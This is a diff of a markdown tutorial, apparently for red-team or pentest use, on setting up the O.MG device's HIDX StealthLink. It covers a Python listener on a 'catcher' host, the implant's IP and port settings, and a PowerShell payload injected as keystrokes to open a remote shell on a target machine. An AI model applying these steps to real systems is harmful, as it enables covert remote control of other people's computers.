@@ -25,11 +25,12 @@
  - We will be using a Linux system to act as the Catcher Host. In this guide we will be using `Ubuntu 22.04` for this guide. 
    - Installing or setting up a Linux system is not covered here. 
  - Make sure the desired port can be used. _You may need to adapt your firewall settings_
-    For example if we use TCP Port 1234, you run the following `iptables` command:
+    
+For example if we use TCP Port 1234, you run the following `iptables` command:
     ```bash
     sudo iptables -I INPUT -m tcp -p tcp --dport 1234 -j ACCEPT
     ```
- - Ensure Python3 and screeen is installed by doing:
+ - Ensure Python3 and screen is installed by doing:
    ```bash
    sudo apt update
    sudo apt install -y python3 python3-pip screen
@@ -45,15 +46,15 @@
      ```bash
      wget https://raw.githubusercontent.com/O-MG/O.MG-Firmware/beta/tools/HIDX/python/stealthlink-client-universal.py
      ```
- - Once you've downloaded the Universal Client, it is time to launch it. Start by opening screen by typing the command:
+ - Once you've downloaded the Universal Client, it is time to launch it. Start by opening a screen session via the command:
    ```bash
    screen
    ```
- - Once screen is launched it will open a new shell type the following:
+ - Once screen is launched it will open a new shell. Insert the following:
    ```bash
    python3 stealthlink-client-universal.py 0.0.0.0 1234
    ```
-   Note: This instructs the client to listen on all addresses on port TCP 1234
+   Note: This instructs the client to listen on all addresses on TCP port 1234
    
  - If successful, the listener should be running and you are able to interact with clients once they connect. You should see the following message if successfully launched
    ```
@@ -67,15 +68,15 @@
  
 ### Information Gathered:
 
-Make sure to copy the IP address of the catcher system! 
+Make sure to copy/note the IP address of the listening catcher system! 
 
 
 ## 3. Configuring the O.MG Device
 - Browse the web administration page and navigate to the ⛭Settings menu and select `USB` tab
 - Take note of the VID and PID values you assigned to your device, as you will need them in a moment. 
 _Note: Default is Vendor ID is `D3C0` and Product ID is `D34D`_
--  Scroll down to the HIDX Settings section and configure the desired IP and Port. Use the  IP of the device Linux system created above.
-_Note: You must use a valid IPv4 address and TCP Port which the O.MG device can connect to_
+-  Scroll down to the HIDX Settings section and configure the desired IP and Port. Use the IP of the system configured above.
+_Note: You must use a valid IPv4 address and TCP Port, which the O.MG device can connect to_
 - Click the "Change Settings" button
 - Toggle on `HIDX TCP`
 - Toggle on `HIDX AutoStart at Boot`
@@ -93,7 +94,7 @@ Ensure you copy the VENDOR and PRODUCT IDs!
 ## 4. The Payload
 
 
-There are multiple ways to deploy or deliver the payload to the target host, described here is taking the script and converting it to DuckyScript3-Style Syntax. . Our proof of concept, written in PowerShell, can be downloaded here [`win-hidshell.ps1 PoC`](https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/powershell/win-hidshell.ps1). Other methods such as `Invoke-WebRequest` can be used to download the payload but are not covered here. 
+There are multiple ways to deploy or deliver the payload to the target host, described here is taking the script and converting it to DuckyScript3-Style Syntax. . Our proof of concept, written in PowerShell, can be downloaded here [`win-hidshell.ps1 PoC`](https://github.com/O-MG/O.MG-Firmware/blob/beta/tools/HIDX/powershell/win-hidshell.ps1). Other methods such as `Invoke-WebRequest` may be used to deploy the payload but are not covered here. 
 
 ### DuckyScript Ready Payload
 
@@ -347,7 +348,14 @@ WIN_SAVEANDSTARTCMD(win-hidxshell.ps1)
 - Have the target machine be logged in to an Administrator account (for proof-of-concept purposes)
 - Plug the O.MG and wait a few seconds 
 - If successful, you should see a monentary flash of windows as the payload saves the contents and runs it. 
-- This will drop the powershell script in `%USERPROFILE%\win-hidxshell.ps1`, if you want to launch this again, you can directly call this command. 
+
+If everything went successful, and the listener has a connection to the O.MG device, Powershell commands and syntax can now be used to interact with the system remotely.
+
+![Py execution](https://imgur.com/G6EN61d.png)
+
+_Keep in mind: A network connection is only established between your host and the OMG device, slow connections may be expected. The target system does not need any network connection at all._
+
+- The example payload will drop the powershell script in `%USERPROFILE%\win-hidxshell.ps1`, if you want to launch this again, you can directly call this script manually. 
 
 ## 7. (Optional) If you run into problems
 
